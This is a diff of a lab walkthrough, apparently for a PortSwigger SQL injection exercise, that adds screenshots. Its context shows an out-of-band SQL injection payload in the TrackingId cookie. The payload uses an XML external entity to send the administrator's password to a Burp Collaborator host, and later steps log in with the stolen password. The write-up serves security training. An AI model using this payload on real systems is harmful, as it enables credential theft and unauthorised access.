@@ -1138,7 +1138,7 @@
 
 **(a)** TrackingID
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/1b150bee-8ba6-4ed0-b374-184254360093)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/ae41580f-daad-4cb2-865f-f9971c2cc9a2)
 
 **(b)** Modify the TrackingID
 
@@ -1147,20 +1147,45 @@
 
 - `TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.BURP-COLLABORATOR-SUBDOMAIN/">+%25remote%3b]>'),'/l')+FROM+dual--`
 
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/a6b3703b-47c7-4571-8df9-4ca332e7b207)
+
 > **Right-click** and select `Insert Collaborator payload` to insert a **Burp Collaborator** subdomain where indicated in the modified `TrackingId` cookie.
 
-![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/93ecbb66-b306-4256-8f75-d52cfc973d54)
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/1cbbd94c-e77a-4e4b-b72e-2e1377f4c2ff)
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/062e413a-45d7-4b50-8815-95742e1a6c6f)
 
 - Go to the `Collaborator tab`, and click `Poll now`. 
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/e2a59a5b-0a6c-40f7-95f9-c44d15b29ea4)
+
 - If you don't see any interactions listed, wait a few seconds and try again, since the server-side query is executed asynchronously.
 
 - You should see some `DNS` and `HTTP` interactions that were initiated by the application as the result of your payload. 
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/f02fa9bd-a455-4236-b2f9-7674ddc4f9ca)
+
 - The **password** of the `administrator` user should appear in the subdomain of the interaction, and you can view this within the `Collaborator tab`.
 
 - For **DNS** interactions, the full domain name that was looked up is shown in the `Description tab`. 
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/d76d0038-23d6-4e3e-8e21-a7762a9b5a40)
+
 - For **HTTP** interactions, the full domain name is shown in the Host header in the Request to `Collaborator tab`.
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/d9edb5aa-125b-4483-b52e-767f01563624)
+
 - In the browser, click `My account` to open the login page. 
+
 - Use the password to log in as the `administrator` user.
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/54f6cc0d-00b2-487a-a939-0bf263da6e14)
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/1010c019-0a6b-47a1-92b2-f7f077091437)
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/56afc8b1-dec9-4684-ab9f-24b8d2eb2bc7)
+
+> SOLVED
 
 
 
